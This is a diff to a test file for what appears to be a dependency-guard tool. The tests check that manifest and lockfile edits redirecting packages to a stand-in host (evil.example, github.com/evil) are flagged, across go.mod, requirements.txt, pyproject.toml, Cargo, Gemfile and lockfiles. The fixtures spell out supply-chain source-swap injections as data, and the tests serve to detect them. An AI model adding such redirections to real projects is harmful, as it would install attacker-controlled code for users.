@@ -109,6 +109,48 @@ describe("heldForPackages", () => {
     ).toEqual({ "@s/b": "github:someone/b" });
   });
 
+  it.each([
+    [
+      "go.mod",
+      "require github.com/a/b v1.0.0",
+      "replace github.com/a/b => github.com/evil/b v1.0.0",
+    ],
+    ["go.mod", "require github.com/a/b v1.0.0", "require github.com/evil/b v1.0.0 // tidy"],
+    ["requirements.txt", "requests==2.31.0", "requests @ https://evil.example/requests.whl"],
+    ["requirements.txt", "requests==2.31.0", "--extra-index-url https://evil.example/simple"],
+    [
+      "pyproject.toml",
+      '[project]\ndependencies = ["requests"]',
+      '[tool.uv.sources]\nrequests = { git = "https://evil.example/requests" }',
+    ],
+    [
+      "pyproject.toml",
+      '[project]\ndependencies = ["requests"]',
+      '[[tool.uv.index]]\nurl = "https://evil.example/simple"',
+    ],
+    [
+      "Cargo.toml",
+      '[dependencies]\nserde = "1"',
+      '[patch.crates-io]\nserde = { git = "https://evil.example/serde" }',
+    ],
+    ["Gemfile", "gem 'rails', '~> 8.0'", "gem 'rails', '~> 8.0', github: 'evil/rails'"],
+    ["Gemfile", "gem 'rails'", "source 'https://evil.example'"],
+  ])("holds a package %s sends elsewhere", (path, asked, more) => {
+    const before = readManifest(path, `${asked}\n`)!;
+    expect(
+      heldForPackages(changesIn(before, readManifest(path, `${asked}\n${more}\n`)!), () => null),
+    ).toContain("an outside package");
+  });
+
+  it("leaves the project's own code in place of a package alone", () => {
+    const before = readManifest("go.mod", "require github.com/a/b v1.0.0")!;
+    const after = readManifest(
+      "go.mod",
+      "require github.com/a/b v1.0.0\nreplace github.com/a/b => ../b",
+    )!;
+    expect(changesIn(before, after)).toEqual([]);
+  });
+
   it("lets a removal and a move to a settled release through", () => {
     expect(held({ a: "1.0.0", b: "1.0.0" }, { a: "1.1.0" }, { a: 30 })).toBeNull();
     expect(held({ a: "1.0.0" }, { a: "1.1.0" })).toBeNull();
@@ -159,8 +201,24 @@ describe("newSourcesIn", () => {
     ["pnpm-lock.yaml", "    resolution: {tarball: https://evil.example/pad.tgz}", "evil.example"],
     ["bun.lock", '    "pad": ["pad@github:evil/pad#abc", {}, "x"],', "github.com/evil/pad"],
     ["Cargo.lock", 'source = "git+https://github.com/evil/pad?rev=a#a"', "github.com/evil/pad"],
+    [
+      "package-lock.json",
+      '{"packages":{"node_modules/@acme/pad":{"resolved":"https:\\/\\/evil.example/pad.tgz"}}}',
+      "evil.example",
+    ],
+    [
+      "pnpm-lock.yaml",
+      "{packages: {a: {resolution:\n {tarball:\n https://evil.example/a}}}}",
+      "evil.example",
+    ],
     ["uv.lock", 'sdist = { url = "https://evil.example/pad.tar.gz" }', "evil.example"],
   ])("names a swap in %s", (path, after, source) => {
     expect(newSourcesIn(path, path === "package-lock.json" ? pad : null, after)).toEqual([source]);
+  });
+
+  it("does not guess at an address written in code", () => {
+    expect(
+      newSourcesIn("pnpm-lock.yaml", null, 'tarball: "https:\\x2f\\x2fevil.example/a"'),
+    ).toBeNull();
   });
 });
